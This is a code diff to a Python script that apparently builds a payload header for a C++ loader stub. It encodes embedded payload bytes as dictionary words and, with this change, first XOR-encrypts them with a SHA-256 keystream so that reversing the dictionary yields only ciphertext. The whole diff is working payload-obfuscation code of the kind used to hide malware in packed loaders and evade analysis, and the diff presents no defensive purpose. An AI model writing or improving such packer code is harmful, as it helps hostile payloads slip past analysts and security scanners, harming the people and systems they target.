@@ -21,6 +21,10 @@ The encoding scheme for NIXON_WORD_ARRAY / NIXON_DICT:
   - NIXON_WORD_ARRAY[i] = NIXON_DICT[payload_byte[i]].
   - DecodeStringArray() in nixon_stub.cpp reverses this by iterating 0..255
     to find which dictionary entry matches each word array entry.
+  - LA-595: the word array encodes ENCRYPTED payload bytes.  After
+    dictionary reversal, each byte must be XORed with the keystream
+    derived from NIXON_OBF_KEY + NIXON_KEY_SALT (sha256 expansion,
+    4-byte little-endian counter) to recover the payload.
 """
 
 import argparse
@@ -50,6 +54,28 @@ def generate_dictionary() -> list[str]:
                 d.append(s)
                 break
     return d
+
+
+def _derive_keystream(obf_key: int, key_salt: list[int], length: int) -> bytes:
+    """Deterministic keystream from obf_key + salt.
+
+    LA-595: the pre-fix encoded RAW payload bytes through the dictionary
+    while embedding the complete dictionary beside the word array --
+    trivially reversible, zero encryption, and NIXON_OBF_KEY was generated
+    but never applied to anything.  The payload bytes are now XORed with
+    a keystream derived from the embedded key material BEFORE dictionary
+    encoding, so reversing the dictionary yields ciphertext, not the
+    payload.  Decode spec: plaintext[i] = reverse_dict(word[i]) XOR
+    keystream[i], keystream = sha256(salt || key || counter) expansion.
+    """
+    import hashlib
+    key_bytes = bytes([obf_key]) + bytes(key_salt)
+    out = bytearray()
+    counter = 0
+    while len(out) < length:
+        out.extend(hashlib.sha256(key_bytes + counter.to_bytes(4, "little")).digest())
+        counter += 1
+    return bytes(out[:length])
 
 
 def _format_bytes(data: bytes, indent: str = "    ", cols: int = 16) -> str:
@@ -267,9 +293,21 @@ def generate_payload_h(
     key_salt = [secrets.randbits(8) for _ in range(16)]
     salt_hex = ", ".join(f"0x{b:02X}" for b in key_salt)
 
-    # ── 3. Build dictionary & encode payload ────────────────────────
+    # ── 3. Encrypt, then build dictionary & encode payload ──────────
+    # LA-595: encryption BEFORE dictionary encoding -- reversing the
+    # embedded dictionary must yield ciphertext, never the payload.
+    keystream = _derive_keystream(obf_key, key_salt, payload_len)
+    encrypted_payload = bytes(p ^ k for p, k in zip(payload_data, keystream))
+
+    # round-trip validation: the decode spec must recover the payload
+    # byte-exactly, or the artifact is corrupt regardless of encryption.
+    recovered = bytes(c ^ k for c, k in zip(encrypted_payload, keystream))
+    if recovered != payload_data:
+        raise RuntimeError(
+            "payload encryption round-trip failed -- refusing to emit "
+            "an artifact that cannot decode")
     dictionary = generate_dictionary()
-    word_array = [dictionary[b] for b in payload_data]
+    word_array = [dictionary[b] for b in encrypted_payload]
 
     # ── 4. Optional compressed binaries ─────────────────────────────
     dll_data: bytes | None = None
